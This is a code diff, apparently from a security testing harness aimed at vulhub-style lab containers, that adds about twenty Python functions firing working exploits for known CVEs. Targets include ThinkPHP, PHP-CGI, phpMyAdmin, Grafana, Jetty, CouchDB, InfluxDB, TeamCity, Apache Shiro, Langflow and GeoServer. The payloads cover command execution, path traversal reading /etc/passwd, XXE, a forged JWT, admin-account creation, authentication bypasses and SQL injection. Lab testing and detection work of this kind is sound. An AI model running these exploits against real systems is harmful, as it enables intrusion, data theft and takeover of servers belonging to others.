@@ -1382,6 +1382,398 @@ def _attack_python_unpickle(host: str, port: int) -> tuple[int, dict[str, object
     }
 
 
+def _marker_probe(
+    method: str,
+    host: str,
+    port: int,
+    path: str,
+    effect: str,
+    markers: tuple[str, ...],
+    *,
+    headers: dict[str, str] | None = None,
+    body: str | None = None,
+    schemes: tuple[str, ...] = ("http",),
+) -> tuple[int, dict[str, object]]:
+    request_headers = {"X-Forwarded-For": ATTACKER_IP}
+    if headers:
+        request_headers.update(headers)
+    status: int | None = None
+    response = ""
+    scheme = schemes[0]
+    last_error: Exception | None = None
+    for candidate in schemes:
+        try:
+            status, _response_headers, response = _http_exchange(
+                method, f"{candidate}://{host}:{port}{path}", request_headers, body
+            )
+            scheme = candidate
+            break
+        except httpx.HTTPError as exc:
+            last_error = exc
+    if status is None:
+        if last_error is not None:
+            raise last_error
+        raise RuntimeError("attack probe failed without a response")
+    indicators: dict[str, object] = {
+        "headers": request_headers,
+        "method": method,
+        "path": path,
+        "http_status": status,
+        "exploit": True,
+        "effect": effect,
+        "effect_verified": all(marker in response for marker in markers),
+        "response_excerpt": response[:1024],
+    }
+    if body is not None:
+        indicators["body"] = body
+    if schemes != ("http",):
+        indicators["scheme"] = scheme
+    return 1, indicators
+
+
+def _attack_thinkphp_5_0_23_rce(host: str, port: int) -> tuple[int, dict[str, object]]:
+    return _marker_probe(
+        "POST",
+        host,
+        port,
+        "/index.php?s=captcha",
+        "thinkphp5_method_construct_command_execution_id",
+        ("uid=",),
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+        body="_method=__construct&filter[]=system&method=get&server[REQUEST_METHOD]=id",
+    )
+
+
+def _attack_php_8_1_backdoor(host: str, port: int) -> tuple[int, dict[str, object]]:
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        "/",
+        "php_8_1_dev_user_agentt_backdoor_eval",
+        ("int(54289)",),
+        headers={"User-Agentt": "zerodiumvar_dump(233*233);"},
+    )
+
+
+def _attack_php_cve_2012_1823(host: str, port: int) -> tuple[int, dict[str, object]]:
+    return _marker_probe(
+        "POST",
+        host,
+        port,
+        "/index.php?-d+allow_url_include%3don+-d+auto_prepend_file%3dphp%3a//input",
+        "php_cgi_query_arg_auto_prepend_command_execution_id",
+        ("uid=",),
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+        body='<?php echo shell_exec("id"); ?>',
+    )
+
+
+def _attack_php_xxe(host: str, port: int) -> tuple[int, dict[str, object]]:
+    body = (
+        '<?xml version="1.0" encoding="utf-8"?> \n'
+        "<!DOCTYPE xxe [\n"
+        "<!ELEMENT name ANY >\n"
+        '<!ENTITY xxe SYSTEM "file:///etc/passwd" >]>\n'
+        "<root>\n"
+        "<name>&xxe;</name>\n"
+        "</root>"
+    )
+    return _marker_probe(
+        "POST",
+        host,
+        port,
+        "/simplexml_load_string.php",
+        "php_libxml_xxe_passwd_read",
+        ("root:",),
+        headers={"Content-Type": "application/xml"},
+        body=body,
+    )
+
+
+def _attack_phpmyadmin_cve_2018_12613(host: str, port: int) -> tuple[int, dict[str, object]]:
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        "/index.php?target=db_sql.php%253f/../../../../../../../../etc/passwd",
+        "phpmyadmin_target_param_lfi_passwd_read",
+        ("root:",),
+    )
+
+
+def _attack_rails_cve_2019_5418(host: str, port: int) -> tuple[int, dict[str, object]]:
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        "/robots",
+        "action_view_accept_header_passwd_read",
+        ("root:",),
+        headers={"Accept": "../../../../../../../../etc/passwd{{"},
+    )
+
+
+def _attack_nexus_cve_2024_4956(host: str, port: int) -> tuple[int, dict[str, object]]:
+    path = "/%2F%2F%2F%2F%2F%2F%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd"
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        path,
+        "jetty_canonical_path_traversal_passwd_read",
+        ("root:",),
+    )
+
+
+def _attack_grafana_cve_2021_43798(host: str, port: int) -> tuple[int, dict[str, object]]:
+    # Percent-encoded separators keep httpx from squashing the traversal path.
+    path = "/public/plugins/alertlist/" + "..%2f" * 15 + "etc%2fpasswd"
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        path,
+        "plugin_path_traversal_passwd_read",
+        ("root:",),
+    )
+
+
+def _attack_glassfish_cve_2017_1000028(host: str, port: int) -> tuple[int, dict[str, object]]:
+    path = "/theme/META-INF/" + "%c0%ae%c0%ae/" * 10 + "etc/passwd"
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        path,
+        "utf8_overlong_path_traversal_passwd_read",
+        ("root:",),
+        schemes=("https", "http"),
+    )
+
+
+def _attack_jetty_cve_2021_28169(host: str, port: int) -> tuple[int, dict[str, object]]:
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        "/static?/%2557EB-INF/web.xml",
+        "concat_servlet_double_decode_web_xml_read",
+        ("<web-app",),
+    )
+
+
+def _attack_node_cve_2017_14849(host: str, port: int) -> tuple[int, dict[str, object]]:
+    # Percent-encoded separators keep httpx from squashing the traversal path.
+    path = "/static/..%2f..%2f..%2fa%2f..%2f..%2f..%2f..%2fetc%2fpasswd"
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        path,
+        "node_normalize_path_traversal_passwd_read",
+        ("root:",),
+    )
+
+
+def _attack_minio_cve_2023_28432(host: str, port: int) -> tuple[int, dict[str, object]]:
+    return _marker_probe(
+        "POST",
+        host,
+        port,
+        "/minio/bootstrap/v1/verify",
+        "bootstrap_verify_env_disclosure",
+        ("MINIO_ROOT_PASSWORD",),
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+        body="",
+    )
+
+
+def _attack_influxdb_cve_2019_20933(host: str, port: int) -> tuple[int, dict[str, object]]:
+    token = (
+        "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9"
+        ".eyJ1c2VybmFtZSI6ImFkbWluIiwiZXhwIjoyOTg2MzQ2MjY3fQ"
+        ".LJDvEy5zvSEpA_C6pnK3JJFkUKGq9eEi8T2wdum3R_s"
+    )
+    return _marker_probe(
+        "POST",
+        host,
+        port,
+        "/query",
+        "empty_jwt_secret_auth_bypass_show_users",
+        ('"results"', "admin"),
+        headers={
+            "Content-Type": "application/x-www-form-urlencoded",
+            "Authorization": f"Bearer {token}",
+        },
+        body="db=sample&q=show+users",
+    )
+
+
+def _attack_couchdb_cve_2017_12635(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP, "Content-Type": "application/json"}
+    path = "/_users/org.couchdb.user:vulhub"
+    url = f"http://{host}:{port}{path}"
+    normal_body = '{"type": "user", "name": "vulhub", "roles": ["_admin"], "password": "vulhub"}'
+    bypass_body = (
+        '{"type": "user", "name": "vulhub", "roles": ["_admin"], "roles": [], "password": "vulhub"}'
+    )
+    baseline_status, _baseline_headers, _baseline_response = _http_exchange(
+        "PUT", url, headers, normal_body
+    )
+    status, _response_headers, response = _http_exchange("PUT", url, headers, bypass_body)
+    return 1, {
+        "headers": headers,
+        "method": "PUT",
+        "path": path,
+        "body": bypass_body,
+        "http_status": status,
+        "baseline_status": baseline_status,
+        "exploit": True,
+        "effect": "duplicate_roles_key_privilege_escalation",
+        "effect_verified": (
+            baseline_status == 403 and status in (201, 202) and '"ok":true' in response
+        ),
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_teamcity_cve_2024_27198(host: str, port: int) -> tuple[int, dict[str, object]]:
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        "/hax?jsp=/app/rest/users;.jsp",
+        "jsp_parameter_path_param_auth_bypass_user_list",
+        ("<users", "username"),
+    )
+
+
+def _attack_docker_unauthorized_rce(host: str, port: int) -> tuple[int, dict[str, object]]:
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        "/version",
+        "docker_remote_api_unauthenticated_version_disclosure",
+        ('"ApiVersion"',),
+    )
+
+
+def _attack_langflow_cve_2025_3248(host: str, port: int) -> tuple[int, dict[str, object]]:
+    body = json.dumps(
+        {
+            "code": (
+                "@exec(\"raise Exception(__import__('subprocess')"
+                ".check_output(['id']))\")\ndef foo():\n  pass"
+            )
+        }
+    )
+    return _marker_probe(
+        "POST",
+        host,
+        port,
+        "/api/v1/validate/code",
+        "validate_code_decorator_exec_command_execution_id",
+        ("uid=",),
+        headers={"Content-Type": "application/json"},
+        body=body,
+    )
+
+
+def _attack_appweb_cve_2018_8715(host: str, port: int) -> tuple[int, dict[str, object]]:
+    base_url = f"http://{host}:{port}/"
+    baseline_status, _baseline_headers, _baseline_body = _http_exchange(
+        "GET", base_url, {"X-Forwarded-For": ATTACKER_IP}
+    )
+    forged_headers = {"X-Forwarded-For": ATTACKER_IP, "Authorization": "Digest username=admin"}
+    status, response_headers, response = _http_exchange("GET", base_url, forged_headers)
+    cookie = response_headers.get("set-cookie", "").split(";", 1)[0]
+    follow_status: int | None = None
+    follow_response = ""
+    count = 2
+    if cookie:
+        follow_headers = dict(forged_headers)
+        follow_headers["Cookie"] = cookie
+        follow_status, _follow_headers, follow_response = _http_exchange(
+            "GET", base_url, follow_headers
+        )
+        count += 1
+    return count, {
+        "headers": forged_headers,
+        "method": "GET",
+        "path": "/",
+        "http_status": status,
+        "baseline_status": baseline_status,
+        "followup_status": follow_status,
+        "set_cookie_present": bool(cookie),
+        "exploit": True,
+        "effect": "appweb_digest_empty_password_auth_bypass",
+        "effect_verified": (
+            baseline_status in (401, 403)
+            and status == 200
+            and bool(cookie)
+            and follow_status == 200
+            and bool(follow_response)
+        ),
+        "response_excerpt": (follow_response or response)[:1024],
+    }
+
+
+def _attack_shiro_cve_2020_1957(host: str, port: int) -> tuple[int, dict[str, object]]:
+    base_url = f"http://{host}:{port}"
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    baseline_status, _baseline_headers, baseline_body = _http_exchange(
+        "GET", f"{base_url}/admin/", headers
+    )
+    path = "/xxx/..;/admin/"
+    status, _response_headers, response = _http_exchange("GET", f"{base_url}{path}", headers)
+    return 2, {
+        "headers": headers,
+        "method": "GET",
+        "path": path,
+        "http_status": status,
+        "baseline_status": baseline_status,
+        "exploit": True,
+        "effect": "path_parameter_auth_bypass_admin_access",
+        "effect_verified": (
+            baseline_status in (301, 302, 303, 307)
+            and status == 200
+            and bool(response)
+            and response != baseline_body
+        ),
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_owncloud_cve_2023_49103(host: str, port: int) -> tuple[int, dict[str, object]]:
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        "/apps/graphapi/vendor/microsoft/microsoft-graph/tests/GetPhpInfo.php/.css",
+        "graphapi_phpinfo_endpoint_disclosure",
+        ("phpinfo()", "PHP Version"),
+    )
+
+
+def _attack_geoserver_cve_2023_25157(host: str, port: int) -> tuple[int, dict[str, object]]:
+    path = (
+        "/geoserver/ows?service=wfs&version=1.0.0&request=GetFeature"
+        "&typeName=vulhub:example&CQL_FILTER=strStartsWith%28name%2C%27x%27%27%29"
+        "+%3D+true+and+1%3D%28SELECT+CAST+%28%28SELECT+version%28%29%29"
+        "+AS+integer%29%29+--+%27%29+%3D+true"
+    )
+    return _marker_probe(
+        "GET",
+        host,
+        port,
+        path,
+        "ogc_cql_filter_sqli_version_disclosure",
+        ("PostgreSQL",),
+    )
+
+
 def _attack_http_generic(host: str, port: int) -> tuple[int, dict[str, object]]:
     try:
         headers = {"X-Forwarded-For": ATTACKER_IP}
@@ -2820,6 +3212,27 @@ _ATTACK_PROBES_BY_PATH.update(
         "zabbix/cve-2016-10134": _attack_zabbix_cve_2016_10134,
         "joomla/cve-2023-23752": _attack_joomla_cve_2023_23752,
         "python/unpickle": _attack_python_unpickle,
+        "thinkphp/5.0.23-rce": _attack_thinkphp_5_0_23_rce,
+        "php/8.1-backdoor": _attack_php_8_1_backdoor,
+        "php/cve-2012-1823": _attack_php_cve_2012_1823,
+        "php/php_xxe": _attack_php_xxe,
+        "phpmyadmin/cve-2018-12613": _attack_phpmyadmin_cve_2018_12613,
+        "rails/cve-2019-5418": _attack_rails_cve_2019_5418,
+        "nexus/cve-2024-4956": _attack_nexus_cve_2024_4956,
+        "grafana/cve-2021-43798": _attack_grafana_cve_2021_43798,
+        "glassfish/cve-2017-1000028": _attack_glassfish_cve_2017_1000028,
+        "jetty/cve-2021-28169": _attack_jetty_cve_2021_28169,
+        "node/cve-2017-14849": _attack_node_cve_2017_14849,
+        "minio/cve-2023-28432": _attack_minio_cve_2023_28432,
+        "influxdb/cve-2019-20933": _attack_influxdb_cve_2019_20933,
+        "couchdb/cve-2017-12635": _attack_couchdb_cve_2017_12635,
+        "teamcity/cve-2024-27198": _attack_teamcity_cve_2024_27198,
+        "docker/unauthorized-rce": _attack_docker_unauthorized_rce,
+        "langflow/cve-2025-3248": _attack_langflow_cve_2025_3248,
+        "appweb/cve-2018-8715": _attack_appweb_cve_2018_8715,
+        "shiro/cve-2020-1957": _attack_shiro_cve_2020_1957,
+        "owncloud/cve-2023-49103": _attack_owncloud_cve_2023_49103,
+        "geoserver/cve-2023-25157": _attack_geoserver_cve_2023_25157,
     }
 )
 
